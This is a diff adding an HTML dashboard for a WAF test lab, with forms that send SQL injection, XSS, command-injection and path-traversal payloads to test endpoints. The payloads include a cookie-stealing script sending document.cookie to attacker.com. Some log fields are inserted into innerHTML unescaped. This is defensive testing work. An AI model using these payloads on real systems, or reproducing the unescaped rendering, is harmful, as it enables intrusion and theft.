@@ -1,0 +1,562 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WAF Test Lab</title>
+<script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.0/dist/chart.umd.min.js"></script>
+<style>
+  :root {
+    --bg:       #0d0f14;
+    --bg2:      #151820;
+    --bg3:      #1c2030;
+    --border:   #2a2f3d;
+    --text:     #e2e4ea;
+    --text2:    #7a7f94;
+    --text3:    #4a4f62;
+    --green:    #4ade80;
+    --red:      #f87171;
+    --yellow:   #fbbf24;
+    --blue:     #60a5fa;
+    --cyan:     #22d3ee;
+    --purple:   #a78bfa;
+    --font:     'Courier New', 'Consolas', monospace;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { background: var(--bg); color: var(--text); font-family: var(--font); font-size: 13px; line-height: 1.5; }
+
+  /* ── LAYOUT ── */
+  .root { display: grid; grid-template-rows: 44px 1fr; height: 100vh; }
+  .header { display: flex; align-items: center; justify-content: space-between; padding: 0 20px; border-bottom: 1px solid var(--border); background: var(--bg2); }
+  .header-logo { font-size: 14px; font-weight: bold; color: var(--cyan); letter-spacing: 0.1em; }
+  .header-meta { font-size: 11px; color: var(--text2); display: flex; gap: 16px; align-items: center; }
+  .status-dot { width: 7px; height: 7px; border-radius: 50%; background: var(--green); display: inline-block; margin-right: 5px; animation: pulse 2s infinite; }
+  @keyframes pulse { 0%,100%{opacity:1} 50%{opacity:0.4} }
+
+  .main { display: grid; grid-template-columns: 380px 1fr 320px; overflow: hidden; }
+
+  /* ── LEFT: REQUEST PANEL ── */
+  .panel { display: flex; flex-direction: column; border-right: 1px solid var(--border); overflow: hidden; }
+  .panel-header { padding: 10px 14px; border-bottom: 1px solid var(--border); background: var(--bg2); display: flex; align-items: center; justify-content: space-between; }
+  .panel-title { font-size: 11px; color: var(--text2); letter-spacing: 0.1em; text-transform: uppercase; }
+  .panel-body { flex: 1; overflow-y: auto; padding: 14px; display: flex; flex-direction: column; gap: 12px; }
+
+  .tabs { display: flex; background: var(--bg2); border-bottom: 1px solid var(--border); }
+  .tab { padding: 8px 14px; font-size: 11px; cursor: pointer; color: var(--text2); border-bottom: 2px solid transparent; letter-spacing: 0.05em; transition: all 0.1s; }
+  .tab:hover { color: var(--text); }
+  .tab.active { color: var(--cyan); border-bottom-color: var(--cyan); }
+
+  .section { display: none; flex-direction: column; gap: 10px; }
+  .section.active { display: flex; }
+
+  .field-label { font-size: 10px; color: var(--text2); letter-spacing: 0.1em; text-transform: uppercase; margin-bottom: 3px; }
+  input, textarea {
+    width: 100%; background: var(--bg3); border: 1px solid var(--border); color: var(--text);
+    padding: 8px 10px; font-family: var(--font); font-size: 12px; border-radius: 4px; outline: none;
+    transition: border-color 0.15s;
+  }
+  input:focus, textarea:focus { border-color: var(--cyan); }
+  textarea { resize: vertical; min-height: 72px; }
+
+  .btn {
+    padding: 8px 14px; border: 1px solid var(--border); border-radius: 4px;
+    font-family: var(--font); font-size: 12px; cursor: pointer; background: var(--bg3);
+    color: var(--text); transition: all 0.1s; width: 100%; text-align: left;
+  }
+  .btn:hover { background: var(--border); }
+  .btn.method { display: flex; align-items: center; gap: 8px; }
+  .method-badge { font-size: 10px; padding: 1px 6px; border-radius: 3px; font-weight: bold; }
+  .get  { background: #1d4a2a; color: var(--green); }
+  .post { background: #1d2f4a; color: var(--blue); }
+  .del  { background: #4a1d1d; color: var(--red); }
+
+  .hint-box { background: var(--bg3); border: 1px solid var(--border); border-left: 3px solid var(--yellow); border-radius: 4px; padding: 8px 10px; }
+  .hint-box .hint-title { font-size: 10px; color: var(--yellow); margin-bottom: 4px; letter-spacing: 0.08em; }
+  .hint-payload { font-size: 11px; color: var(--text2); cursor: pointer; padding: 1px 0; transition: color 0.1s; }
+  .hint-payload:hover { color: var(--cyan); }
+
+  .response-box { background: var(--bg3); border: 1px solid var(--border); border-radius: 4px; padding: 10px; font-size: 11px; display: none; white-space: pre-wrap; word-break: break-all; }
+  .response-box.visible { display: block; }
+  .response-box.blocked { border-color: var(--red); color: var(--red); }
+  .response-box.passed { border-color: var(--green); color: var(--green); }
+
+  .user-info { background: var(--bg3); border: 1px solid var(--green); border-radius: 4px; padding: 6px 10px; font-size: 11px; color: var(--green); display: none; }
+  .user-info.visible { display: block; }
+
+  /* ── CENTER: LOG STREAM ── */
+  .log-panel { display: flex; flex-direction: column; overflow: hidden; }
+  .log-stream { flex: 1; overflow-y: auto; padding: 8px; display: flex; flex-direction: column; gap: 3px; }
+  .log-entry { padding: 5px 8px; border-radius: 3px; border-left: 3px solid; font-size: 11px; cursor: pointer; transition: background 0.1s; }
+  .log-entry:hover { filter: brightness(1.15); }
+  .log-entry.blocked { border-color: var(--red);   background: rgba(248,113,113,0.06); }
+  .log-entry.passed  { border-color: var(--green); background: rgba(74,222,128,0.06); }
+  .log-row { display: flex; gap: 8px; align-items: baseline; }
+  .log-time   { color: var(--text3); min-width: 52px; }
+  .log-method { min-width: 32px; }
+  .log-path   { color: var(--text2); flex: 1; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+  .log-status { font-size: 10px; padding: 0 6px; border-radius: 10px; }
+  .log-status.blocked { background: rgba(248,113,113,0.2); color: var(--red); }
+  .log-status.passed  { background: rgba(74,222,128,0.2); color: var(--green); }
+  .log-payload { font-size: 10px; color: var(--text3); margin-top: 1px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+  .log-detail { font-size: 10px; margin-top: 3px; color: var(--text2); display: none; }
+  .log-entry.expanded .log-detail { display: block; }
+
+  .log-empty { display: flex; align-items: center; justify-content: center; flex: 1; color: var(--text3); font-size: 11px; }
+
+  /* ── RIGHT: STATS & GRAPH ── */
+  .stats-panel { display: flex; flex-direction: column; overflow: hidden; }
+  .stats-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 1px; background: var(--border); border-bottom: 1px solid var(--border); }
+  .stat-box { background: var(--bg2); padding: 12px 14px; }
+  .stat-val { font-size: 22px; font-weight: bold; }
+  .stat-lbl { font-size: 10px; color: var(--text2); margin-top: 1px; letter-spacing: 0.08em; }
+  .stat-box.total  .stat-val { color: var(--blue); }
+  .stat-box.block  .stat-val { color: var(--red); }
+  .stat-box.pass   .stat-val { color: var(--green); }
+  .stat-box.rate   .stat-val { color: var(--yellow); }
+
+  .chart-section { padding: 12px 14px; border-bottom: 1px solid var(--border); }
+  .chart-title { font-size: 10px; color: var(--text2); letter-spacing: 0.1em; text-transform: uppercase; margin-bottom: 8px; }
+
+  .cat-list { padding: 12px 14px; flex: 1; overflow-y: auto; }
+  .cat-row { display: flex; align-items: center; gap: 8px; margin-bottom: 6px; }
+  .cat-name { font-size: 11px; color: var(--text2); width: 80px; text-transform: uppercase; }
+  .cat-bar { flex: 1; height: 4px; background: var(--bg3); border-radius: 2px; overflow: hidden; }
+  .cat-fill { height: 100%; border-radius: 2px; transition: width 0.3s; }
+  .cat-count { font-size: 11px; color: var(--text3); min-width: 20px; text-align: right; }
+
+  /* ── AI DETAIL ── */
+  .detail-overlay { position: fixed; inset: 0; background: rgba(0,0,0,0.7); display: none; z-index: 100; align-items: center; justify-content: center; }
+  .detail-overlay.visible { display: flex; }
+  .detail-box { background: var(--bg2); border: 1px solid var(--border); border-radius: 6px; padding: 20px; width: 480px; max-height: 80vh; overflow-y: auto; }
+  .detail-close { float: right; cursor: pointer; color: var(--text2); font-size: 16px; }
+  .detail-close:hover { color: var(--text); }
+  .detail-title { font-size: 13px; color: var(--cyan); margin-bottom: 12px; }
+  .detail-row { display: flex; justify-content: space-between; padding: 5px 0; border-bottom: 1px solid var(--border); font-size: 12px; }
+  .detail-key { color: var(--text2); }
+  .detail-val { color: var(--text); }
+  .detail-val.red    { color: var(--red); }
+  .detail-val.green  { color: var(--green); }
+  .detail-val.yellow { color: var(--yellow); }
+
+  .prog-bar { width: 100%; height: 6px; background: var(--bg3); border-radius: 3px; overflow: hidden; margin-top: 2px; }
+  .prog-fill { height: 100%; border-radius: 3px; transition: width 0.4s; }
+
+  ::-webkit-scrollbar { width: 4px; }
+  ::-webkit-scrollbar-track { background: transparent; }
+  ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 2px; }
+</style>
+</head>
+<body>
+
+<div class="root">
+  <!-- HEADER -->
+  <div class="header">
+    <div class="header-logo">◈ WAF TEST LAB</div>
+    <div class="header-meta">
+      <span><span class="status-dot"></span>Flask Server</span>
+      <span id="loggedUser" style="color: var(--green); display:none"></span>
+      <span style="color:var(--text3)">|</span>
+      <span>AI: RandomForest + Rules</span>
+    </div>
+  </div>
+
+  <div class="main">
+    <!-- ══ LEFT: REQUEST ══ -->
+    <div class="panel">
+      <div class="tabs">
+        <div class="tab active" onclick="switchTab('login')">POST /login</div>
+        <div class="tab" onclick="switchTab('board')">GET /posts</div>
+        <div class="tab" onclick="switchTab('write')">POST /posts</div>
+      </div>
+      <div class="panel-body">
+
+        <!-- LOGIN -->
+        <div class="section active" id="sec-login">
+          <div class="user-info" id="userInfo"></div>
+          <div>
+            <div class="field-label">Username</div>
+            <input id="loginUser" value="admin" />
+          </div>
+          <div>
+            <div class="field-label">Password</div>
+            <input id="loginPass" value="" placeholder="비밀번호 또는 공격 페이로드" />
+          </div>
+          <button class="btn method" onclick="doLogin()">
+            <span class="method-badge post">POST</span>/api/login
+          </button>
+          <div class="response-box" id="loginResp"></div>
+
+          <div class="hint-box">
+            <div class="hint-title">🔥 SQLi 페이로드 (클릭하면 자동 입력)</div>
+            <div class="hint-payload" onclick="setPayload('loginPass', &quot;' OR '1'='1&quot;)">» ' OR '1'='1</div>
+            <div class="hint-payload" onclick="setPayload('loginPass', &quot;' OR 1=1--&quot;)">» ' OR 1=1--</div>
+            <div class="hint-payload" onclick="setPayload('loginPass', &quot;admin'--&quot;)">» admin'--</div>
+            <div class="hint-payload" onclick="setPayload('loginPass', &quot;1; DROP TABLE users--&quot;)">» 1; DROP TABLE users--</div>
+            <div class="hint-payload" onclick="setPayload('loginPass', &quot;1 AND SLEEP(5)--&quot;)">» 1 AND SLEEP(5)-- (Time-based)</div>
+          </div>
+        </div>
+
+        <!-- BOARD -->
+        <div class="section" id="sec-board">
+          <div>
+            <div class="field-label">Search Query (?q=)</div>
+            <input id="searchQ" placeholder="검색어 또는 공격 페이로드" />
+          </div>
+          <button class="btn method" onclick="doSearch()">
+            <span class="method-badge get">GET</span>/api/posts?q=...
+          </button>
+          <div class="response-box" id="searchResp"></div>
+
+          <div class="hint-box">
+            <div class="hint-title">🔥 SQLi / XSS 페이로드</div>
+            <div class="hint-payload" onclick="setPayload('searchQ', &quot;UNION SELECT username,password FROM users--&quot;)">» UNION SELECT ... FROM users--</div>
+            <div class="hint-payload" onclick="setPayload('searchQ', &quot;' OR 1=1--&quot;)">» ' OR 1=1-- (전체 조회 시도)</div>
+            <div class="hint-payload" onclick="setPayload('searchQ', &quot;<script>alert(document.cookie)</script>&quot;)">» &lt;script&gt;alert(document.cookie)</div>
+            <div class="hint-payload" onclick="setPayload('searchQ', &quot;<img src=x onerror=alert(1)>&quot;)">» &lt;img onerror=alert(1)&gt;</div>
+            <div class="hint-payload" onclick="setPayload('searchQ', '../../etc/passwd')">» ../../etc/passwd</div>
+          </div>
+        </div>
+
+        <!-- WRITE -->
+        <div class="section" id="sec-write">
+          <div>
+            <div class="field-label">Title</div>
+            <input id="postTitle" placeholder="게시글 제목" />
+          </div>
+          <div>
+            <div class="field-label">Content</div>
+            <textarea id="postContent" placeholder="내용 또는 XSS 페이로드"></textarea>
+          </div>
+          <button class="btn method" onclick="doWrite()">
+            <span class="method-badge post">POST</span>/api/posts
+          </button>
+          <div class="response-box" id="writeResp"></div>
+
+          <div class="hint-box">
+            <div class="hint-title">🔥 XSS / CMD 페이로드</div>
+            <div class="hint-payload" onclick="setPayload('postContent', &quot;<script>document.location='http://attacker.com?c='+document.cookie</script>&quot;)">» Cookie Stealing XSS</div>
+            <div class="hint-payload" onclick="setPayload('postContent', &quot;<svg onload=alert(1)>&quot;)">» SVG onload XSS</div>
+            <div class="hint-payload" onclick="setPayload('postContent', '| cat /etc/passwd')">» Command Injection</div>
+            <div class="hint-payload" onclick="setPayload('postContent', 'normal content that is safe')">» 정상 요청</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- ══ CENTER: LOG ══ -->
+    <div class="log-panel">
+      <div class="panel-header">
+        <span class="panel-title">Request Log Stream</span>
+        <div style="display:flex;gap:8px">
+          <button class="btn" style="width:auto;padding:3px 10px;font-size:10px" onclick="clearLogs()">CLEAR</button>
+          <button class="btn" style="width:auto;padding:3px 10px;font-size:10px" onclick="loadLogs()">REFRESH</button>
+        </div>
+      </div>
+      <div class="log-stream" id="logStream">
+        <div class="log-empty" id="logEmpty">요청을 보내면 로그가 표시됩니다</div>
+      </div>
+    </div>
+
+    <!-- ══ RIGHT: STATS ══ -->
+    <div class="stats-panel" style="border-left:1px solid var(--border)">
+      <div class="panel-header">
+        <span class="panel-title">Statistics</span>
+      </div>
+      <div class="stats-grid">
+        <div class="stat-box total"><div class="stat-val" id="sTotal">0</div><div class="stat-lbl">TOTAL</div></div>
+        <div class="stat-box block"><div class="stat-val" id="sBlocked">0</div><div class="stat-lbl">BLOCKED</div></div>
+        <div class="stat-box pass"><div class="stat-val" id="sPassed">0</div><div class="stat-lbl">PASSED</div></div>
+        <div class="stat-box rate"><div class="stat-val" id="sRate">0%</div><div class="stat-lbl">BLOCK RATE</div></div>
+      </div>
+
+      <div class="chart-section">
+        <div class="chart-title">탐지 추이 (최근 20건)</div>
+        <canvas id="trendChart" height="100"></canvas>
+      </div>
+
+      <div class="cat-list">
+        <div class="chart-title">카테고리별 탐지</div>
+        <div id="catList"></div>
+
+        <div style="margin-top:14px">
+          <div class="chart-title">WAF vs AI 탐지</div>
+          <div class="cat-row">
+            <div class="cat-name">WAF Rule</div>
+            <div class="cat-bar"><div class="cat-fill" id="barWaf" style="background:var(--red);width:0%"></div></div>
+            <div class="cat-count" id="cntWaf">0</div>
+          </div>
+          <div class="cat-row">
+            <div class="cat-name">AI Only</div>
+            <div class="cat-bar"><div class="cat-fill" id="barAi" style="background:var(--purple);width:0%"></div></div>
+            <div class="cat-count" id="cntAi">0</div>
+          </div>
+          <div class="cat-row">
+            <div class="cat-name">PASSED</div>
+            <div class="cat-bar"><div class="cat-fill" id="barPass" style="background:var(--green);width:0%"></div></div>
+            <div class="cat-count" id="cntPass">0</div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- DETAIL OVERLAY -->
+<div class="detail-overlay" id="detailOverlay" onclick="closeDetail(event)">
+  <div class="detail-box">
+    <span class="detail-close" onclick="document.getElementById('detailOverlay').classList.remove('visible')">✕</span>
+    <div class="detail-title" id="dTitle">요청 상세</div>
+    <div id="dContent"></div>
+  </div>
+</div>
+
+<script>
+let trendChart = null;
+let logData = [];
+let catCounts = {};
+
+// ── Tab ──────────────────────────────────────
+function switchTab(name) {
+  document.querySelectorAll('.tab').forEach((t,i) => t.classList.toggle('active', ['login','board','write'][i] === name));
+  document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
+  document.getElementById('sec-' + name).classList.add('active');
+}
+
+// ── Payload helper ───────────────────────────
+function setPayload(id, val) {
+  document.getElementById(id).value = val;
+}
+
+// ── API calls ────────────────────────────────
+async function doLogin() {
+  const u = document.getElementById('loginUser').value;
+  const p = document.getElementById('loginPass').value;
+  const resp = await callApi('POST', '/api/login', {username: u, password: p});
+  showResp('loginResp', resp);
+  if (resp.success) {
+    const ui = document.getElementById('userInfo');
+    ui.textContent = `✓ Logged in as: ${resp.user}`;
+    ui.classList.add('visible');
+    document.getElementById('loggedUser').textContent = `user: ${resp.user}`;
+    document.getElementById('loggedUser').style.display = 'inline';
+  }
+  if (resp.log) appendLog(resp.log);
+  loadStats();
+}
+
+async function doSearch() {
+  const q = document.getElementById('searchQ').value;
+  const resp = await callApi('GET', `/api/posts?q=${encodeURIComponent(q)}`);
+  showResp('searchResp', resp);
+  if (resp.log) appendLog(resp.log);
+  loadStats();
+}
+
+async function doWrite() {
+  const t = document.getElementById('postTitle').value;
+  const c = document.getElementById('postContent').value;
+  const resp = await callApi('POST', '/api/posts', {title: t, content: c});
+  showResp('writeResp', resp);
+  if (resp.log) appendLog(resp.log);
+  loadStats();
+}
+
+async function callApi(method, url, body) {
+  const opts = { method, headers: {'Content-Type': 'application/json'} };
+  if (body) opts.body = JSON.stringify(body);
+  const r = await fetch(url, opts);
+  return await r.json();
+}
+
+function showResp(id, data) {
+  const el = document.getElementById(id);
+  el.classList.add('visible');
+  const blocked = data.blocked || !data.success;
+  el.className = `response-box visible ${blocked ? 'blocked' : 'passed'}`;
+  el.textContent = JSON.stringify(data, null, 2);
+}
+
+// ── Log ──────────────────────────────────────
+function appendLog(entry) {
+  logData.unshift(entry);
+  if (logData.length > 50) logData.pop();
+  renderLogs();
+}
+
+async function loadLogs() {
+  const resp = await callApi('GET', '/api/logs');
+  logData = resp.logs || [];
+  renderLogs();
+  updateStats(resp.stats || {});
+  updateCharts(resp.logs || []);
+}
+
+async function loadStats() {
+  const resp = await callApi('GET', '/api/logs');
+  updateStats(resp.stats || {});
+  updateCharts(resp.logs || []);
+}
+
+async function clearLogs() {
+  await fetch('/api/logs/clear', {method:'DELETE'});
+  logData = [];
+  catCounts = {};
+  renderLogs();
+  updateStats({});
+  updateCharts([]);
+}
+
+function renderLogs() {
+  const stream = document.getElementById('logStream');
+  const empty  = document.getElementById('logEmpty');
+
+  if (!logData.length) {
+    empty.style.display = 'flex';
+    while (stream.children.length > 1) stream.removeChild(stream.lastChild);
+    return;
+  }
+  empty.style.display = 'none';
+
+  // rebuild
+  const nodes = logData.map(e => {
+    const div = document.createElement('div');
+    div.className = `log-entry ${e.final ? 'blocked' : 'passed'}`;
+    div.onclick = () => { div.classList.toggle('expanded'); showDetail(e); };
+
+    const method_color = {GET: '#4ade80', POST: '#60a5fa', DELETE: '#f87171'}[e.method] || '#e2e4ea';
+    const payload_short = e.payload ? e.payload.substring(0, 60) : '(empty)';
+    const waf_tag  = e.waf.blocked ? `<span style="color:var(--red)">[WAF:${e.waf.category||'?'}]</span>` : '';
+    const ai_conf  = (e.ai.confidence * 100).toFixed(0);
+
+    div.innerHTML = `
+      <div class="log-row">
+        <span class="log-time">${e.timestamp}</span>
+        <span class="log-method" style="color:${method_color}">${e.method}</span>
+        <span class="log-path">${e.path}</span>
+        <span class="log-status ${e.final ? 'blocked' : 'passed'}">${e.final ? 'BLOCK' : 'PASS'}</span>
+      </div>
+      <div class="log-payload">${escHtml(payload_short)}</div>
+      <div class="log-detail">
+        ${waf_tag} AI: ${e.ai.label} (${ai_conf}%) ${e.waf.rule !== 'NONE' ? '| Rule: '+e.waf.rule : ''}
+      </div>
+    `;
+    return div;
+  });
+
+  // replace children after empty marker
+  while (stream.children.length > 1) stream.removeChild(stream.lastChild);
+  nodes.forEach(n => stream.appendChild(n));
+}
+
+function escHtml(s) {
+  return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+}
+
+// ── Detail overlay ───────────────────────────
+function showDetail(e) {
+  document.getElementById('dTitle').textContent = `[${e.id}] ${e.method} ${e.path}`;
+  const severity_color = {critical:'var(--red)', high:'var(--red)', medium:'var(--yellow)', low:'var(--text2)'}[e.waf.severity] || 'var(--text2)';
+  const ai_pct = (e.ai.confidence * 100).toFixed(1);
+
+  document.getElementById('dContent').innerHTML = `
+    <div class="detail-row"><span class="detail-key">Timestamp</span><span class="detail-val">${e.timestamp}</span></div>
+    <div class="detail-row"><span class="detail-key">Payload</span><span class="detail-val" style="max-width:280px;word-break:break-all">${escHtml(e.payload||'')}</span></div>
+    <div class="detail-row"><span class="detail-key">Final Decision</span><span class="detail-val ${e.final?'red':'green'}">${e.final ? '🚫 BLOCKED' : '✅ PASSED'}</span></div>
+    <div style="margin:10px 0 4px;font-size:10px;color:var(--text2);letter-spacing:.1em">WAF ANALYSIS</div>
+    <div class="detail-row"><span class="detail-key">WAF Blocked</span><span class="detail-val ${e.waf.blocked?'red':'green'}">${e.waf.blocked ? 'YES' : 'NO'}</span></div>
+    <div class="detail-row"><span class="detail-key">Rule</span><span class="detail-val">${e.waf.rule}</span></div>
+    <div class="detail-row"><span class="detail-key">Category</span><span class="detail-val">${e.waf.category||'-'}</span></div>
+    <div class="detail-row"><span class="detail-key">Severity</span><span class="detail-val" style="color:${severity_color}">${e.waf.severity||'-'}</span></div>
+    <div class="detail-row"><span class="detail-key">Reason</span><span class="detail-val" style="max-width:280px;word-break:break-all">${e.waf.reason||'-'}</span></div>
+    <div style="margin:10px 0 4px;font-size:10px;color:var(--text2);letter-spacing:.1em">AI ANALYSIS</div>
+    <div class="detail-row"><span class="detail-key">AI Blocked</span><span class="detail-val ${e.ai.blocked?'red':'green'}">${e.ai.blocked ? 'YES' : 'NO'}</span></div>
+    <div class="detail-row"><span class="detail-key">Label</span><span class="detail-val ${e.ai.label==='malicious'?'red':'green'}">${e.ai.label}</span></div>
+    <div class="detail-row">
+      <span class="detail-key">Confidence</span>
+      <span class="detail-val ${parseFloat(ai_pct)>=60?'red':parseFloat(ai_pct)>=30?'yellow':'green'}">${ai_pct}%</span>
+    </div>
+    <div class="prog-bar"><div class="prog-fill" style="width:${ai_pct}%;background:${parseFloat(ai_pct)>=60?'var(--red)':parseFloat(ai_pct)>=30?'var(--yellow)':'var(--green)'}"></div></div>
+  `;
+  document.getElementById('detailOverlay').classList.add('visible');
+}
+
+function closeDetail(e) {
+  if (e.target.id === 'detailOverlay') document.getElementById('detailOverlay').classList.remove('visible');
+}
+
+// ── Stats ─────────────────────────────────────
+function updateStats(s) {
+  document.getElementById('sTotal').textContent   = s.total   || 0;
+  document.getElementById('sBlocked').textContent = s.blocked || 0;
+  document.getElementById('sPassed').textContent  = s.passed  || 0;
+  const rate = s.total ? Math.round((s.blocked/s.total)*100) : 0;
+  document.getElementById('sRate').textContent = rate + '%';
+
+  const total = s.total || 1;
+  const waf   = s.waf_only || 0;
+  const ai    = s.ai_only  || 0;
+  const pass  = s.passed   || 0;
+  const max   = Math.max(waf, ai, pass, 1);
+
+  document.getElementById('barWaf').style.width  = (waf/max*100)  + '%';
+  document.getElementById('barAi').style.width   = (ai/max*100)   + '%';
+  document.getElementById('barPass').style.width = (pass/max*100) + '%';
+  document.getElementById('cntWaf').textContent  = waf;
+  document.getElementById('cntAi').textContent   = ai;
+  document.getElementById('cntPass').textContent = pass;
+}
+
+function updateCharts(logs) {
+  // trend (last 20, reversed for time order)
+  const recent = [...logs].reverse().slice(-20);
+  const labels  = recent.map(e => e.timestamp);
+  const blocked = recent.map(e => e.final ? 1 : 0);
+  const passed  = recent.map(e => e.final ? 0 : 1);
+
+  if (trendChart) {
+    trendChart.data.labels = labels;
+    trendChart.data.datasets[0].data = blocked;
+    trendChart.data.datasets[1].data = passed;
+    trendChart.update('none');
+  } else {
+    const ctx = document.getElementById('trendChart');
+    trendChart = new Chart(ctx, {
+      type: 'bar',
+      data: {
+        labels,
+        datasets: [
+          { label: 'Blocked', data: blocked, backgroundColor: 'rgba(248,113,113,0.7)', borderWidth: 0 },
+          { label: 'Passed',  data: passed,  backgroundColor: 'rgba(74,222,128,0.5)',  borderWidth: 0 },
+        ]
+      },
+      options: {
+        responsive: true, plugins: { legend: { display: false } },
+        scales: {
+          x: { stacked: true, ticks: { color: '#4a4f62', font: { size: 9 } }, grid: { color: '#2a2f3d' } },
+          y: { stacked: true, ticks: { color: '#4a4f62', font: { size: 9 }, stepSize: 1 }, grid: { color: '#2a2f3d' } }
+        }
+      }
+    });
+  }
+
+  // category breakdown
+  const cats = {};
+  logs.forEach(e => { if (e.waf.category) cats[e.waf.category] = (cats[e.waf.category]||0) + 1; });
+  const catEl = document.getElementById('catList');
+  const catColors = { sqli:'var(--red)', xss:'var(--yellow)', cmdi:'var(--purple)', path_traversal:'var(--cyan)' };
+  const maxCat = Math.max(...Object.values(cats), 1);
+  catEl.innerHTML = Object.entries(cats).sort((a,b)=>b[1]-a[1]).map(([k,v]) => `
+    <div class="cat-row">
+      <div class="cat-name">${k}</div>
+      <div class="cat-bar"><div class="cat-fill" style="background:${catColors[k]||'var(--blue)'};width:${v/maxCat*100}%"></div></div>
+      <div class="cat-count">${v}</div>
+    </div>
+  `).join('');
+}
+
+// ── Init ─────────────────────────────────────
+loadLogs();
+setInterval(loadLogs, 5000);
+</script>
+</body>
+</html>
